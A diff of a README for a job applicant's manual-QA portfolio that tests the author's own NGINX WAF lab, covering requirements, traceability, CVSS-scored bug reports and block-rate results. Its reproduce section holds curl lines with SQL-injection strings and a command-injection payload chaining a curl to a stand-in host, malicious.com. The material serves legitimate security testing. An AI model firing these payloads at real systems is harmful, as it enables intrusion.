@@ -1,30 +1,96 @@
 # Manual QA Portfolio — Tal Apelfeld
 
-A portfolio of manual QA work — test plans, test cases, bug reports, exploratory testing notes, API testing, and checklists. Sample artifacts are written against a fictional e-commerce web application and follow the formats commonly seen in industry tooling (Jira, Postman, Confluence).
+A complete manual-QA bundle produced against my own **NGINX Security Lab** project: requirements, test cases, a bidirectional traceability matrix, formal bug reports for documented WAF bypasses (with CVSS v3.1 scoring), an IEEE 829-style test plan, and a test summary report.
+
+Every claim in any document here is backed by a `REQ-NNN`, `TC-NNN`, or `BUG-NNN` link to its source — the bundle is self-contained and auditable.
+
+> **System under test:** [NGINX Security Lab](https://github.com/TalApelfeld/nginx-security-lab) — a self-contained WAF testing lab (vulnerable Node.js target + NGINX regex-based WAF + Python attack generator + log analyzer, all in Docker Compose). The lab and this QA bundle were built solo.
 
 ## About me
 
-Hi, I'm **Tal Apelfeld** — a B.Sc. Computer Science student at **Holon Institute of Technology (HIT)** in my final year (expected graduation **October 2026**). I'm looking for a **junior manual QA role** where I can apply the testing instincts I've already been using day-to-day — reproducing user issues under real go-live pressure, writing functional and integration test cases on a startup product, and building an automated security-testing pipeline that scored my own work and reported the gaps honestly.
+Hi, I'm **Tal Apelfeld** — B.Sc. Computer Science student at **Holon Institute of Technology (HIT)** in my final year (expected graduation October 2026), looking for a **junior manual QA role**.
 
-### What I've actually done that's QA-shaped
+This portfolio exists because most "junior QA portfolios" test someone else's app. Mine tests a system **I built** — which means I had to do the part recruiters actually care about: read code I might be biased about, *attack my own design*, and report the defects honestly with CVSS scoring and suggested fixes, not just say "looks good to me."
 
-- **SAP End-User Trainer & Go-Live Support — Sheba Medical Center (2025 – April 2026).** Worked on one of Israel's largest healthcare SAP rollouts (migration from Tafnit to SAP). In the hypercare phase I reproduced end-user issues against the live system, triaged them under time pressure, and worked with developers to get them fixed before the next clinical shift relied on the affected workflow.
-- **Synclable (2023–2024) — startup developer with embedded test responsibilities.** Built full-stack features for a recycling-rewards platform (React + Node.js + MongoDB) and ran **functional and integration testing across the development lifecycle**, reducing regression bugs before release.
-- **NGINX Security Lab — solo personal project.** Built a Python automated test suite (~37 payloads across SQLi, XSS, path traversal, command injection) that fires at a containerized target, parses the NGINX logs, and reports per-category block rates. Measured my own WAF ruleset at SQLi 90% / XSS 100% / path traversal 100% / command injection 67% — and documented the specific payloads that bypassed each rule as known limitations. The "test your own work and honestly report what fails" habit is what I want to bring to a QA role.
-- **Smart Crosswalk (Nov 2025 – Jun 2026) — HIT industry-partnered project, 3-person team, real pilot with Holon Municipality.** Worked across all three layers (Python AI service, Node.js backend, React frontend) of an AI pedestrian-safety system deployed at two intersections in Holon. Integration-tested the cross-layer event flow (camera → Python detection → backend alert → Socket.IO broadcast → React UI patch → LoRaWAN LED trigger) end-to-end.
+### Why this portfolio is worth looking at
 
-### Why manual QA
+- **It's a real system, not a fictional one.** Every test case here runs against working containers you can stand up locally with `make start`. Every `curl` command in `test-cases.md` is executable.
+- **The defects are real defects.** The 4 bug reports document genuine WAF bypasses found while testing — including `1' AND '1'='1` (SQLi conjunction-only form, no `OR`/`UNION`/comment markers) and `localhost && curl ...` (the `&&` operator isn't in the command-injection regex at all).
+- **The block-rate numbers match the published baseline.** SQLi 90%, XSS 100%, Path Traversal 100%, Cmd Injection 67%, overall 89.2% — measured, not estimated.
+- **The artifacts cross-reference each other.** REQ-007 traces to TC-005, TC-009 (Fail), and BUG-001; you can walk any requirement to its tests to its defects in one hop.
 
-I'm naturally the person who notices when things don't add up. I like reproducing odd behavior, narrowing it to a minimal repro, and writing it up so a developer can fix it without needing to come back to me for clarification. The SAP go-live taught me that a clearly-written defect with steps, environment, and impact is the single highest-leverage thing a QA person produces — it determines whether the bug gets fixed today or sits in the backlog for a quarter.
+### QA-shaped experience I'm bringing in
 
-I'm pursuing manual QA as the role where I can be most useful day one, while growing into automation over the next 1–2 years (I've already done structured Python test automation in the NGINX Security Lab — I just want the manual side first to build the domain instincts).
+- **SAP End-User Trainer & Go-Live Support — Sheba Medical Center (2025 – April 2026).** Hypercare-phase support during one of Israel's largest healthcare SAP rollouts (Tafnit → SAP). Reproduced end-user issues against the live system, triaged under time pressure, communicated repros to developers so issues got fixed before the next clinical shift.
+- **Synclable (2023–2024).** Full-stack developer on a recycling-rewards platform (React + Node.js + MongoDB); ran functional and integration testing across the lifecycle, reducing regression bugs before release.
+- **Smart Crosswalk (Nov 2025 – Jun 2026).** 3-person HIT industry-partnered project, real pilot with Holon Municipality at two intersections. Integration-tested the cross-layer event flow (camera → Python YOLOv8 detection → Node.js backend → Socket.IO broadcast → React UI → LoRaWAN LED) end-to-end.
 
-### What's next on my learning path
+## Recommended reading order
 
-- ISTQB Foundation Level — planned
-- Stronger SQL for test data verification (currently working tier — PostgreSQL)
-- Hands-on with Playwright / Selenium for browser automation
-- Deeper API contract testing — schema validation, Postman test scripts at scale
+For a recruiter or hiring reviewer skimming, read top-to-bottom:
+
+1. **[`test-plan.md`](test-plan.md)** — IEEE 829-style test plan: scope, approach, pass/fail criteria, risk, schedule.
+2. **[`requirements.md`](requirements.md)** — 16 testable requirements (`REQ-001`..`REQ-016`) synthesized from the project README, NGINX config, and Compose topology. Excel-friendly: **[`requirements.csv`](requirements.csv)**.
+3. **[`test-cases.md`](test-cases.md)** — 32 detailed test cases (`TC-001`..`TC-032`) with curl-runnable steps, expected/actual results, and defect links. Excel-friendly: **[`test-cases.csv`](test-cases.csv)**.
+4. **[`rtm.md`](rtm.md)** — the Requirements Traceability Matrix in GitHub-rendered Markdown. Canonical version: **[`rtm.csv`](rtm.csv)** (opens in Excel / Google Sheets).
+5. **[`bug-reports/`](bug-reports/)** — 4 formal bug reports for the documented WAF bypasses, with CVSS v3.1 vectors, CWE mapping, and suggested fixes. Excel-friendly summary: **[`bug-reports.csv`](bug-reports.csv)**.
+6. **[`test-summary-report.md`](test-summary-report.md)** — IEEE 829-style TSR: results, defects summary, recommendations.
+7. **[`payload-taxonomy.md`](payload-taxonomy.md)** *(bonus)* — adversarial classification of every payload in the attack generator, mapped to the specific WAF regex it targets.
+8. **[`evidence/`](evidence/)** — raw block-rate baseline and evidence artifacts.
+9. **[`templates/`](templates/)** — reusable test-case and bug-report templates I can carry into a new role.
+
+## Cross-reference scheme
+
+| Prefix | Meaning | File |
+|---|---|---|
+| `REQ-NNN` | Requirement | `requirements.md` |
+| `TC-NNN` | Test case | `test-cases.md` |
+| `BUG-NNN` | Defect | `bug-reports/BUG-NNN-*.md` |
+
+IDs are stable. New entries append; deprecated entries are marked but never renumbered. Markdown anchor links follow the pattern `[REQ-001](requirements.md#req-001)` etc.
+
+## Headline results
+
+- **32 test cases executed** — 28 Pass, 4 Fail, 0 Blocked, 0 Not Run.
+- **16 requirements, 100% coverage** — every requirement has ≥ 1 linked test case.
+- **4 defects open**, all corresponding to the WAF gaps already documented in the project README's "Known WAF Gaps" section. CVSS range 7.5 – 9.6.
+- **Overall block rate against the attack corpus: 89.2%** (SQLi 90%, XSS 100%, Path Traversal 100%, Cmd Injection 67%) — matches the lab's published baseline.
+
+## How to reproduce
+
+Every test case in this bundle is reproducible against the lab. Clone the lab repo, then:
+
+```bash
+make start                  # bring up the 3-container stack
+# wait for `docker ps` to show all 3 services as (healthy)
+
+# Execute a representative subset:
+curl -i "http://localhost:8080/search?q=alice"                        # TC-002
+curl -i "http://localhost:8080/search?q=%27%20OR%20%271%27%3D%271"    # TC-005
+curl -i "http://localhost:8080/search?q=1%27%20AND%20%271%27%3D%271"  # TC-009 — BUG-001 reproducer
+curl -i "http://localhost:8080/ping?host=localhost%20%26%26%20curl%20http%3A%2F%2Fmalicious.com"  # TC-023 — BUG-004 reproducer
+
+make attack                 # run the full corpus (37 attack + 4 legit payloads)
+make analyze                # print per-category block rates
+make clean                  # tear down
+```
+
+## Skills demonstrated in this portfolio
+
+- **Test design techniques:** equivalence partitioning, boundary value analysis, decision tables, error guessing, attack/adversarial test design
+- **Test types:** functional, negative, regression, smoke, exploratory, security (OWASP Top 10), HTTP-level API
+- **Test documentation:** IEEE 829 test plan, IEEE 829 test summary report, requirements catalog, test cases, bug reports, requirements traceability matrix (RTM)
+- **Defect engineering:** CVSS v3.1 scoring, CWE mapping, severity vs. priority, suggested fix with code references
+- **Tools I work in:** curl / HTTP, Docker Compose, Postman, Chrome DevTools, Git/GitHub, JIRA, VS Code
+- **Methodologies:** STLC, SDLC, risk-based testing, traceability-first documentation
+- **Adjacent automation:** Python `requests`-based attack runner, regex-based log parser (built as part of the lab; demonstrates I can move into automation later)
+
+## Education & certifications
+
+- **B.Sc. Computer Science** — Holon Institute of Technology (HIT). Expected graduation October 2026.
+- **CompTIA Security+ (SY0-701)** — certified. Background in the OWASP Top 10 directly informs the security-leaning test cases and defect analysis in this portfolio.
+- **Military service:** Fighter Commander, Paratroopers Brigade (2017–2019), led a 15-soldier team. Translates to pressure tolerance, ownership of outcomes, and clear written communication under stress.
+- **Languages:** Hebrew (native), English (fluent), Russian (fluent).
 
 ## Contact
 
@@ -34,35 +100,29 @@ I'm pursuing manual QA as the role where I can be most useful day one, while gro
 - **GitHub:** [github.com/TalApelfeld](https://github.com/TalApelfeld)
 - **Location:** Nes Ziona, Israel — open to Central District / Tel Aviv, hybrid or remote
 
-## What's inside this repo
+## Bundle layout
 
-| Folder | What it shows |
-| --- | --- |
-| [test-plans/](test-plans/) | High-level test plans — scope, approach, risks, entry/exit criteria |
-| [test-cases/](test-cases/) | Step-by-step manual test cases with preconditions, steps, expected results |
-| [bug-reports/](bug-reports/) | Realistic bug reports with severity, repro steps, environment, evidence |
-| [exploratory-testing/](exploratory-testing/) | Session-based testing charters and notes (SBTM-style) |
-| [api-testing/](api-testing/) | Manual API test cases designed for Postman |
-| [checklists/](checklists/) | Smoke, regression, and cross-browser checklists |
-| [templates/](templates/) | Reusable test case and bug report templates |
-| [docs/](docs/) | STLC overview and requirements traceability matrix |
-
-## Skills demonstrated in this portfolio
-
-- **Test design techniques:** equivalence partitioning, boundary value analysis, decision tables, state transitions, error guessing
-- **Test types:** functional, negative, regression, smoke, sanity, exploratory, cross-browser, manual API, usability spot-checks, basic security (XSS / SQLi / account enumeration)
-- **Test documentation:** test plans, test cases, bug reports, requirements traceability
-- **Tools I work in:** Postman, Chrome DevTools, Git / GitHub, JIRA, VS Code, Docker (for spinning up test environments)
-- **Methodologies:** STLC, SDLC, Agile/Scrum, risk-based testing
-- **Bug lifecycle:** triage, prioritization, severity vs. priority, verification, regression after fix
-
-## How to read this portfolio
-
-Start with [`test-plans/ecommerce-test-plan.md`](test-plans/ecommerce-test-plan.md) for the overall approach. From there the test cases, bug reports, and exploratory notes are written against the same fictional product so the artifacts hang together as one coherent body of work. The [`docs/traceability-matrix.csv`](docs/traceability-matrix.csv) file ties requirements → test cases → bugs in one place — it's the easiest way to see how the pieces connect.
-
-## Education & background
-
-- **B.Sc. Computer Science** — Holon Institute of Technology (HIT). Expected graduation October 2026.
-- **CompTIA Security+ (SY0-701)** — certified. Background in the OWASP Top 10 directly informs the security-leaning test cases in this portfolio (account enumeration in `BUG-003`, XSS/SQLi handling in `TC-SRH-008`, authorization scoping in `TC-API-007`).
-- **Military service:** Fighter Commander, Paratroopers Brigade (2017–2019), led a 15-soldier team. Translates to pressure tolerance, ownership of outcomes, and clear written communication under stress — all useful at a go-live or release-day standup.
-- **Languages:** Hebrew (native), English (fluent), Russian (fluent).
+```
+qa-portfolio/
+├── README.md                 # this file
+├── test-plan.md              # IEEE 829 test plan
+├── requirements.md           # REQ-001 .. REQ-016
+├── requirements.csv          # same data, Excel-friendly
+├── test-cases.md             # TC-001 .. TC-032
+├── test-cases.csv            # same data, Excel-friendly
+├── rtm.csv                   # canonical RTM (Excel)
+├── rtm.md                    # RTM (GitHub-rendered)
+├── test-summary-report.md    # IEEE 829 TSR
+├── payload-taxonomy.md       # bonus adversarial-thinking artifact
+├── bug-reports.csv           # defect summary, Excel-friendly
+├── bug-reports/
+│   ├── BUG-001-sqli-and-conjunction-bypass.md
+│   ├── BUG-002-cmdi-semicolon-ls-la-bypass.md
+│   ├── BUG-003-cmdi-semicolon-whoami-bypass.md
+│   └── BUG-004-cmdi-double-ampersand-bypass.md
+├── evidence/
+│   └── block-rate-baseline.txt
+└── templates/                # generic templates for use in new roles
+    ├── test-case-template.md
+    └── bug-report-template.md
+```
